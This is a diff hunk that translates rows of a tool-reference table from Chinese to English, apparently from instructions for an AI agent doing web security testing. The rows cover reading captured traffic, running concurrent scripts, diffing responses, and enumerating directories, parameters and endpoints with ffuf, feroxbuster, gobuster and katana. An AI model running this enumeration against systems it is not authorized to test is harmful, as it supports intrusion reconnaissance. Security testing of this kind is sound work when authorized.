-| 大响应 | `traffic_blob(hash)` 分段取 |
-| 并发脚本 | 写到**本意图工作目录**，用 `python3` 跑，2~5 并发 |
-| 参数差异对照 | 两个响应存成文件后用 `diff_responses` 工具（结构化差分，自动滤噪声；不要用 `diff` 逐字节比——时间戳不同就报"不同"） |
-| 目录/参数枚举 | `ffuf` / `feroxbuster` / `gobuster` |
-| 端点枚举 | `katana`（爬路径） |
-| 中间件协议 | 宿主环境页「中间件协议」组（gmqtt/pika/pymongo/zeep/netmiko…） |
+| Get the baseline traffic | `traffic_search` (the host must be specified) → `traffic_get(id)` to read the raw traffic |
+| Large response | `traffic_blob(hash)` to fetch it in segments |
+| Concurrency script | write it into **this intent's working directory** and run it with `python3`, 2~5 concurrent |
+| Parameter difference comparison | after saving the two responses to files use the `diff_responses` tool (structured diff, automatically filters the noise; do not use `diff` to compare byte by byte — a different timestamp is reported as "different") |
+| Directory/parameter enumeration | `ffuf` / `feroxbuster` / `gobuster` |
+| Endpoint enumeration | `katana` (crawls the paths) |
+| Middleware protocols | the "Middleware Protocols" group of the host environment page (gmqtt/pika/pymongo/zeep/netmiko…) |
